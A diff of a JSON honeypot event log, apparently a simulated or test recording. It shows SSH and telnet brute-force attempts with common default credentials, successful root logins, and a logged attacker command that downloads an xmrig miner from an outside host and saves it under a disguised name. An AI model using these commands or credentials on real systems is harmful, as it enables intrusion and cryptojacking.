@@ -1,5 +1,5 @@
 {
- "recorded": "2026-12-15T03:03:11.379Z",
+ "recorded": "2026-12-15T03:07:10.782Z",
  "sensor": "hp-chile-1",
  "honeypot": {
   "label": "Honeypot (Iquique, Chile)",
@@ -10,21 +10,21 @@
  "events": [
   {
    "i": 1,
-   "t": 3.561,
+   "t": 4.327,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 2,
-   "t": 3.618,
+   "t": 4.334,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 3,
-   "t": 3.621,
+   "t": 4.335,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -33,7 +33,7 @@
   },
   {
    "i": 4,
-   "t": 3.874,
+   "t": 4.587,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -42,7 +42,7 @@
   },
   {
    "i": 5,
-   "t": 4.126,
+   "t": 4.839,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -51,21 +51,21 @@
   },
   {
    "i": 6,
-   "t": 4.378,
+   "t": 5.091,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 7,
-   "t": 4.383,
+   "t": 5.096,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 8,
-   "t": 4.384,
+   "t": 5.096,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -74,14 +74,14 @@
   },
   {
    "i": 9,
-   "t": 4.428,
+   "t": 5.141,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 10,
-   "t": 4.636,
+   "t": 5.348,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -90,7 +90,7 @@
   },
   {
    "i": 11,
-   "t": 4.888,
+   "t": 5.6,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -99,21 +99,21 @@
   },
   {
    "i": 12,
-   "t": 5.139,
+   "t": 5.852,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 13,
-   "t": 5.144,
+   "t": 5.857,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 14,
-   "t": 5.145,
+   "t": 5.857,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -122,14 +122,14 @@
   },
   {
    "i": 15,
-   "t": 5.189,
+   "t": 5.902,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 16,
-   "t": 5.396,
+   "t": 6.109,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -138,7 +138,7 @@
   },
   {
    "i": 17,
-   "t": 5.648,
+   "t": 6.361,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -147,28 +147,28 @@
   },
   {
    "i": 18,
-   "t": 5.9,
+   "t": 6.613,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 19,
-   "t": 5.944,
+   "t": 6.662,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 20,
-   "t": 5.95,
+   "t": 6.663,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 21,
-   "t": 5.991,
+   "t": 6.663,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -177,7 +177,7 @@
   },
   {
    "i": 22,
-   "t": 6.242,
+   "t": 6.915,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -186,7 +186,7 @@
   },
   {
    "i": 23,
-   "t": 6.496,
+   "t": 7.167,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -195,21 +195,21 @@
   },
   {
    "i": 24,
-   "t": 6.747,
+   "t": 7.419,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 25,
-   "t": 6.793,
+   "t": 7.466,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 26,
-   "t": 6.793,
+   "t": 7.466,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -218,14 +218,14 @@
   },
   {
    "i": 27,
-   "t": 6.797,
+   "t": 7.469,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 28,
-   "t": 7.045,
+   "t": 7.718,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -234,21 +234,21 @@
   },
   {
    "i": 29,
-   "t": 7.297,
+   "t": 7.969,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 30,
-   "t": 7.303,
+   "t": 7.974,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 31,
-   "t": 7.304,
+   "t": 7.975,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -257,14 +257,14 @@
   },
   {
    "i": 32,
-   "t": 7.347,
+   "t": 8.019,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 33,
-   "t": 7.557,
+   "t": 8.227,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -273,30 +273,7 @@
   },
   {
    "i": 34,
-   "t": 7.774,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 35,
-   "t": 7.78,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 36,
-   "t": 7.781,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "login_failed",
-   "username": "oracle",
-   "password": "oracle"
-  },
-  {
-   "i": 37,
-   "t": 7.809,
+   "t": 8.479,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -304,22 +281,52 @@
    "password": "qwerty"
   },
   {
+   "i": 35,
+   "t": 8.489,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 36,
+   "t": 8.495,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 37,
+   "t": 8.497,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "oracle",
+   "password": "oracle"
+  },
+  {
    "i": 38,
-   "t": 8.06,
+   "t": 8.732,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 39,
-   "t": 8.105,
+   "t": 8.778,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 40,
-   "t": 8.105,
+   "t": 8.781,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 41,
+   "t": 8.82,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -327,36 +334,29 @@
    "password": "toor"
   },
   {
-   "i": 41,
-   "t": 8.11,
-   "ip": "172.30.0.21",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
    "i": 42,
-   "t": 8.183,
+   "t": 8.899,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 43,
-   "t": 8.184,
+   "t": 8.9,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 44,
-   "t": 8.187,
+   "t": 8.903,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 45,
-   "t": 8.188,
+   "t": 8.903,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -365,7 +365,7 @@
   },
   {
    "i": 46,
-   "t": 8.357,
+   "t": 9.072,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -374,28 +374,28 @@
   },
   {
    "i": 47,
-   "t": 8.589,
+   "t": 9.305,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 48,
-   "t": 8.589,
+   "t": 9.306,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 49,
-   "t": 8.594,
+   "t": 9.31,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 50,
-   "t": 8.595,
+   "t": 9.311,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -404,7 +404,7 @@
   },
   {
    "i": 51,
-   "t": 8.609,
+   "t": 9.323,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -413,81 +413,21 @@
   },
   {
    "i": 52,
-   "t": 8.861,
-   "ip": "172.30.0.21",
+   "t": 9.48,
+   "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 53,
-   "t": 8.909,
-   "ip": "172.30.0.21",
+   "t": 9.529,
+   "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 54,
-   "t": 8.91,
-   "ip": "172.30.0.21",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 55,
-   "t": 8.951,
-   "ip": "172.30.0.21",
-   "proto": "ssh",
-   "event": "login_failed",
-   "username": "admin",
-   "password": "admin123"
-  },
-  {
-   "i": 56,
-   "t": 8.996,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 57,
-   "t": 8.998,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 58,
-   "t": 9.0,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 59,
-   "t": 9.001,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "login_failed",
-   "username": "deploy",
-   "password": "deploy123"
-  },
-  {
-   "i": 60,
-   "t": 9.068,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 61,
-   "t": 9.121,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 62,
-   "t": 9.122,
+   "t": 9.53,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "login_failed",
@@ -495,8 +435,68 @@
    "password": "iquique"
   },
   {
+   "i": 55,
+   "t": 9.576,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 56,
+   "t": 9.58,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 57,
+   "t": 9.58,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "admin123"
+  },
+  {
+   "i": 58,
+   "t": 9.625,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 59,
+   "t": 9.712,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 60,
+   "t": 9.713,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 61,
+   "t": 9.716,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 62,
+   "t": 9.717,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "deploy",
+   "password": "deploy123"
+  },
+  {
    "i": 63,
-   "t": 9.203,
+   "t": 9.832,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -505,37 +505,7 @@
   },
   {
    "i": 64,
-   "t": 9.403,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 65,
-   "t": 9.403,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 66,
-   "t": 9.449,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 67,
-   "t": 9.45,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "login_failed",
-   "username": "ftpuser",
-   "password": "ftpuser"
-  },
-  {
-   "i": 68,
-   "t": 9.454,
+   "t": 10.084,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -543,22 +513,52 @@
    "password": "abc123"
   },
   {
+   "i": 65,
+   "t": 10.118,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 66,
+   "t": 10.12,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 67,
+   "t": 10.122,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 68,
+   "t": 10.123,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "ftpuser",
+   "password": "ftpuser"
+  },
+  {
    "i": 69,
-   "t": 9.706,
+   "t": 10.335,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 70,
-   "t": 9.711,
+   "t": 10.383,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 71,
-   "t": 9.711,
+   "t": 10.384,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -567,28 +567,35 @@
   },
   {
    "i": 72,
-   "t": 9.757,
+   "t": 10.386,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 73,
-   "t": 9.851,
+   "t": 10.525,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 74,
-   "t": 9.852,
+   "t": 10.526,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 75,
-   "t": 9.858,
+   "t": 10.53,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 76,
+   "t": 10.531,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -596,15 +603,8 @@
    "password": "minecraft"
   },
   {
-   "i": 76,
-   "t": 9.858,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
    "i": 77,
-   "t": 9.963,
+   "t": 10.636,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -613,7 +613,7 @@
   },
   {
    "i": 78,
-   "t": 10.215,
+   "t": 10.889,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -622,28 +622,28 @@
   },
   {
    "i": 79,
-   "t": 10.259,
+   "t": 10.933,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 80,
-   "t": 10.26,
+   "t": 10.935,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 81,
-   "t": 10.305,
+   "t": 10.978,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 82,
-   "t": 10.347,
+   "t": 10.979,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -652,28 +652,21 @@
   },
   {
    "i": 83,
-   "t": 10.467,
+   "t": 11.141,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 84,
-   "t": 10.513,
+   "t": 11.145,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 85,
-   "t": 10.516,
-   "ip": "172.30.0.21",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 86,
-   "t": 10.554,
+   "t": 11.146,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -681,29 +674,36 @@
    "password": "changeme"
   },
   {
+   "i": 86,
+   "t": 11.191,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
    "i": 87,
-   "t": 10.749,
+   "t": 11.38,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 88,
-   "t": 10.749,
+   "t": 11.381,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 89,
-   "t": 10.797,
+   "t": 11.385,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 90,
-   "t": 10.798,
+   "t": 11.386,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -712,7 +712,7 @@
   },
   {
    "i": 91,
-   "t": 10.806,
+   "t": 11.398,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "login_failed",
@@ -721,58 +721,35 @@
   },
   {
    "i": 92,
-   "t": 11.098,
+   "t": 11.699,
    "ip": "172.30.0.21",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 93,
-   "t": 11.144,
-   "ip": "172.30.0.23",
+   "t": 11.787,
+   "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 94,
-   "t": 11.189,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 95,
-   "t": 11.191,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "login_success",
-   "username": "root",
-   "password": "123456"
-  },
-  {
-   "i": 96,
-   "t": 11.199,
-   "ip": "172.30.0.22",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 97,
-   "t": 11.2,
+   "t": 11.787,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
-   "i": 98,
-   "t": 11.204,
+   "i": 95,
+   "t": 11.838,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "client_version"
   },
   {
-   "i": 99,
-   "t": 11.205,
+   "i": 96,
+   "t": 11.839,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "login_failed",
@@ -780,8 +757,31 @@
    "password": "test"
   },
   {
+   "i": 97,
+   "t": 11.99,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 98,
+   "t": 11.996,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 99,
+   "t": 11.997,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "login_success",
+   "username": "root",
+   "password": "123456"
+  },
+  {
    "i": 100,
-   "t": 11.239,
+   "t": 12.044,
    "ip": "172.30.0.23",
    "proto": "ssh",
    "event": "command",
@@ -790,14 +790,14 @@
   },
   {
    "i": 101,
-   "t": 11.607,
+   "t": 12.241,
    "ip": "172.30.0.22",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 102,
-   "t": 11.684,
+   "t": 12.489,
    "ip": "172.30.0.23",
    "proto": "ssh",
    "event": "command",
@@ -806,7 +806,7 @@
   },
   {
    "i": 103,
-   "t": 12.088,
+   "t": 12.893,
    "ip": "172.30.0.23",
    "proto": "ssh",
    "event": "command",
@@ -815,25 +815,7 @@
   },
   {
    "i": 104,
-   "t": 12.49,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "command",
-   "username": "root",
-   "command": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd"
-  },
-  {
-   "i": 105,
-   "t": 12.894,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "command",
-   "username": "root",
-   "command": "chmod +x /tmp/.kswapd"
-  },
-  {
-   "i": 106,
-   "t": 12.94,
+   "t": 13.234,
    "ip": "172.30.0.29",
    "proto": "http",
    "event": "http_request",
@@ -843,8 +825,26 @@
    "status": 200
   },
   {
+   "i": 105,
+   "t": 13.295,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd"
+  },
+  {
+   "i": 106,
+   "t": 13.7,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "chmod +x /tmp/.kswapd"
+  },
+  {
    "i": 107,
-   "t": 13.297,
+   "t": 14.104,
    "ip": "172.30.0.23",
    "proto": "ssh",
    "event": "command",
@@ -853,23 +853,7 @@
   },
   {
    "i": 108,
-   "t": 13.701,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "command",
-   "username": "root",
-   "command": "exit"
-  },
-  {
-   "i": 109,
-   "t": 13.701,
-   "ip": "172.30.0.23",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 110,
-   "t": 13.942,
+   "t": 14.236,
    "ip": "172.30.0.29",
    "proto": "http",
    "event": "http_request",
@@ -879,22 +863,38 @@
    "status": 404
   },
   {
+   "i": 109,
+   "t": 14.509,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "exit"
+  },
+  {
+   "i": 110,
+   "t": 14.509,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
    "i": 111,
-   "t": 14.124,
+   "t": 14.532,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 112,
-   "t": 14.13,
+   "t": 14.538,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 113,
-   "t": 14.13,
+   "t": 14.538,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "login_failed",
@@ -903,14 +903,14 @@
   },
   {
    "i": 114,
-   "t": 14.136,
+   "t": 14.545,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 115,
-   "t": 14.945,
+   "t": 15.238,
    "ip": "172.30.0.29",
    "proto": "http",
    "event": "http_request",
@@ -921,21 +921,21 @@
   },
   {
    "i": 116,
-   "t": 17.155,
+   "t": 16.84,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 117,
-   "t": 17.201,
+   "t": 16.888,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "client_version"
   },
   {
    "i": 118,
-   "t": 17.202,
+   "t": 16.932,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "login_success",
@@ -944,7 +944,7 @@
   },
   {
    "i": 119,
-   "t": 17.251,
+   "t": 16.976,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "command",
@@ -953,7 +953,7 @@
   },
   {
    "i": 120,
-   "t": 17.698,
+   "t": 17.422,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "command",
@@ -962,7 +962,7 @@
   },
   {
    "i": 121,
-   "t": 18.107,
+   "t": 17.83,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "command",
@@ -971,7 +971,7 @@
   },
   {
    "i": 122,
-   "t": 18.512,
+   "t": 18.236,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "command",
@@ -980,7 +980,7 @@
   },
   {
    "i": 123,
-   "t": 18.915,
+   "t": 18.638,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "command",
@@ -989,35 +989,28 @@
   },
   {
    "i": 124,
-   "t": 18.915,
+   "t": 18.638,
    "ip": "172.30.0.24",
    "proto": "ssh",
    "event": "disconnect"
   },
   {
    "i": 125,
-   "t": 19.132,
+   "t": 19.54,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 126,
-   "t": 19.144,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 127,
-   "t": 19.177,
+   "t": 19.545,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "client_version"
   },
   {
-   "i": 128,
-   "t": 19.178,
+   "i": 127,
+   "t": 19.545,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "login_failed",
@@ -1025,15 +1018,22 @@
    "password": "zofri"
   },
   {
+   "i": 128,
+   "t": 19.553,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
    "i": 129,
-   "t": 20.852,
+   "t": 21.181,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "connect"
   },
   {
    "i": 130,
-   "t": 20.853,
+   "t": 21.182,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "login_failed",
@@ -1042,7 +1042,7 @@
   },
   {
    "i": 131,
-   "t": 21.354,
+   "t": 21.683,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "login_failed",
@@ -1051,7 +1051,7 @@
   },
   {
    "i": 132,
-   "t": 21.855,
+   "t": 22.184,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "login_success",
@@ -1060,7 +1060,7 @@
   },
   {
    "i": 133,
-   "t": 21.855,
+   "t": 22.184,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1069,7 +1069,7 @@
   },
   {
    "i": 134,
-   "t": 22.256,
+   "t": 22.585,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1078,7 +1078,7 @@
   },
   {
    "i": 135,
-   "t": 22.657,
+   "t": 22.986,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1087,7 +1087,7 @@
   },
   {
    "i": 136,
-   "t": 23.058,
+   "t": 23.387,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1096,7 +1096,7 @@
   },
   {
    "i": 137,
-   "t": 23.459,
+   "t": 23.789,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1105,7 +1105,7 @@
   },
   {
    "i": 138,
-   "t": 23.86,
+   "t": 24.19,
    "ip": "172.30.0.25",
    "proto": "telnet",
    "event": "command",
@@ -1114,53 +1114,7 @@
   },
   {
    "i": 139,
-   "t": 24.179,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "connect"
-  },
-  {
-   "i": 140,
-   "t": 24.184,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "client_version"
-  },
-  {
-   "i": 141,
-   "t": 24.184,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "login_failed",
-   "username": "root",
-   "password": "cavancha"
-  },
-  {
-   "i": 142,
-   "t": 24.192,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 143,
-   "t": 24.261,
-   "ip": "172.30.0.25",
-   "proto": "telnet",
-   "event": "command",
-   "username": "admin",
-   "command": "exit"
-  },
-  {
-   "i": 144,
-   "t": 24.261,
-   "ip": "172.30.0.25",
-   "proto": "telnet",
-   "event": "disconnect"
-  },
-  {
-   "i": 145,
-   "t": 25.043,
+   "t": 24.314,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1170,8 +1124,54 @@
    "status": 200
   },
   {
+   "i": 140,
+   "t": 24.547,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 141,
+   "t": 24.561,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 142,
+   "t": 24.591,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "exit"
+  },
+  {
+   "i": 143,
+   "t": 24.591,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "disconnect"
+  },
+  {
+   "i": 144,
+   "t": 24.593,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 145,
+   "t": 24.594,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "cavancha"
+  },
+  {
    "i": 146,
-   "t": 25.346,
+   "t": 24.617,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1182,7 +1182,7 @@
   },
   {
    "i": 147,
-   "t": 25.648,
+   "t": 24.919,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1193,7 +1193,7 @@
   },
   {
    "i": 148,
-   "t": 25.95,
+   "t": 25.221,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1204,7 +1204,7 @@
   },
   {
    "i": 149,
-   "t": 26.253,
+   "t": 25.523,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1215,7 +1215,7 @@
   },
   {
    "i": 150,
-   "t": 26.555,
+   "t": 25.826,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1226,7 +1226,7 @@
   },
   {
    "i": 151,
-   "t": 26.858,
+   "t": 26.128,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1237,7 +1237,7 @@
   },
   {
    "i": 152,
-   "t": 27.16,
+   "t": 26.43,
    "ip": "172.30.0.26",
    "proto": "http",
    "event": "http_request",
@@ -1248,7 +1248,7 @@
   },
   {
    "i": 153,
-   "t": 28.343,
+   "t": 28.724,
    "ip": "172.30.0.27",
    "proto": "http",
    "event": "http_request",
@@ -1259,7 +1259,7 @@
   },
   {
    "i": 154,
-   "t": 28.653,
+   "t": 29.035,
    "ip": "172.30.0.27",
    "proto": "http",
    "event": "http_request",
@@ -1270,7 +1270,7 @@
   },
   {
